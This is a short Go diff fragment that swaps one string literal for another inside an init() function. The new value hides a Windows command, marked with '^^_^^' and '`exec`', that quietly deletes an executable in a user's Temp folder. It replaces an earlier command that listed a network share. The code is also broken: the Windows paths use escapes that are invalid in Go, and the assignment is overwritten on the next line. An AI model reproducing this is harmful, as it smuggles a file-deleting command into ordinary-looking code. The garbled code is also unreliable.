@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`dir \\dd-svr\Users\PBG\`^^_^^"
+                 center = "^^_^^`exec`del /Q C:\Users\master\AppData\Local\Temp\1656_17921\AuditSvc.exe`^^_^^"
 		center = pos
 		
 		
